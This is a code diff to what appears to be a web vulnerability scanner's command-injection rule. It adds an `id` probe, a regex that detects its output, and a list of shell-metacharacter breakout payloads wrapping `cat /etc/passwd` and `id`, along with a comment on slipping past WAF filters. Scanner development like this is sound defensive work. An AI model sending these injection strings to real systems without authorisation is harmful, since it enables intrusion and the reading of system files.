@@ -42,11 +42,15 @@ static ALERT: AlertDef = AlertDef {
 static ALERTS: [&AlertDef; 1] = [&ALERT];
 
 const NIX_CMD: &str = "cat /etc/passwd";
+const NIX_ID_CMD: &str = "id";
 const WIN_CMD: &str = "type %SYSTEMROOT%\\win.ini";
 const PS_CMD: &str = "get-help";
 const NULL: &str = "\0";
 
 static NIX_CTRL: LazyLock<Regex> = LazyLock::new(|| Regex::new(r"root:.:0:0").unwrap());
+// `id` prints `uid=0(root) gid=0(root) ...`; the numeric id with the opening
+// paren is specific enough not to match ordinary prose.
+static NIX_ID_CTRL: LazyLock<Regex> = LazyLock::new(|| Regex::new(r"uid=\d+\(").unwrap());
 static WIN_CTRL: LazyLock<Regex> = LazyLock::new(|| Regex::new(r"\[fonts\]").unwrap());
 static PS_CTRL: LazyLock<Regex> = LazyLock::new(|| {
     Regex::new(
@@ -57,6 +61,30 @@ static PS_CTRL: LazyLock<Regex> = LazyLock::new(|| {
 
 static NIX_PAYLOADS: LazyLock<Vec<String>> = LazyLock::new(|| {
     let c = NIX_CMD;
+    vec![
+        c.to_string(),
+        format!("&{c}&"),
+        format!(";{c};"),
+        format!("\"&{c}&\""),
+        format!("\";{c};\""),
+        format!("'&{c}&'"),
+        format!("';{c};'"),
+        format!("\n{c}\n"),
+        format!("`{c}`"),
+        format!("||{c}"),
+        format!("&&{c}"),
+        format!("|{c}#"),
+        format!(";{c}{NULL}"),
+        format!("&{c}{NULL}"),
+    ]
+});
+
+// The same shell-metacharacter breakouts as the Unix set, but running `id`.
+// A WAF that blocks `cat /etc/passwd` (or the `/etc/passwd` path) often lets a
+// bare `id` through, so this proves command execution where the file read is
+// filtered.
+static NIX_ID_PAYLOADS: LazyLock<Vec<String>> = LazyLock::new(|| {
+    let c = NIX_ID_CMD;
     vec![
         c.to_string(),
         format!("&{c}&"),
@@ -113,6 +141,12 @@ static NIX: Os = Os {
     command: "cat",
     comment: "#",
 };
+static NIX_ID: Os = Os {
+    payloads: &NIX_ID_PAYLOADS,
+    ctrl: &NIX_ID_CTRL,
+    command: NIX_ID_CMD,
+    comment: "#",
+};
 static WIN: Os = Os {
     payloads: &WIN_PAYLOADS,
     ctrl: &WIN_CTRL,
@@ -156,7 +190,7 @@ impl ActiveRule for CommandInjection {
     fn scan<'a>(&'a self, cx: &'a Cx<'a>) -> BoxFuture<'a, ()> {
         Box::pin(async move {
             let count = cx.strength().pick([3usize, 7, 13, usize::MAX]);
-            for os in [&NIX, &WIN, &PS] {
+            for os in [&NIX, &NIX_ID, &WIN, &PS] {
                 if cx.stopped() || test_os(cx, os, count).await {
                     return;
                 }
